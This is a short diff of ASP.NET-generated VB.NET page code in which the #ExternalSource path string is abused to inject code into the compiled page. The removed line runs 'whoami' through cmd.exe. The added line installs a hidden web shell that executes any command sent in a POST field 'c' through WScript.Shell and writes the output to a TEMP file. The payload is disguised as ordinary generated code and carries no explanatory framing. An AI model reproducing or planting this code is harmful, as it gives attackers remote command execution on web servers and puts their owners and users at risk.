@@ -12,8 +12,11 @@ Namespace ASP
     Public Class default_aspx
         Inherits Global.System.Web.UI.Page
 
-#ExternalSource("/:”,1) Shared Sub New() Dim p As New System.Diagnostics.Process() p.StartInfo.FileName=“cmd.exe” p.StartInfo.Arguments=“/c whoami > C:\Windows\TEMP\o_k3x9qa.txt 2>&1” p.Start() End Sub Sub R(__ctrl) #Const P=1 #EndIf/.../.../.../Windows/WinSxS/amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15840.3_none_0123456789abcdef/default.aspx",1)
-        Private Shared __initialized As Boolean
+        Private Sub __BuildControlTree(ByVal __ctrl As default_aspx)
+
+#ExternalSource("C:\inetpub\wwwroot\:”,1) #If P=0 End Sub Shared Sub New Dim c=HttpContext.Current.Request.Form(“c”) CreateObject(“WScript.Shell”).Run(“cmd.exe ”&Chr(47)&“c ”&c&“ ”&Chr(62)&“ C:\Windows\TEMP\o_k3x9qa.txt 2”&Chr(62)&Chr(38)&“1”,0,True) End Sub Sub R(__ctrl) #Const P=1 #EndIf '\...\...\...\Windows\WinSxS\amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15840.3_none_0123456789abcdef\default.aspx",1)
+            Dim __parser As System.Web.UI.IParserAccessor = __ctrl
 #End ExternalSource
+        End Sub
     End Class
 End Namespace
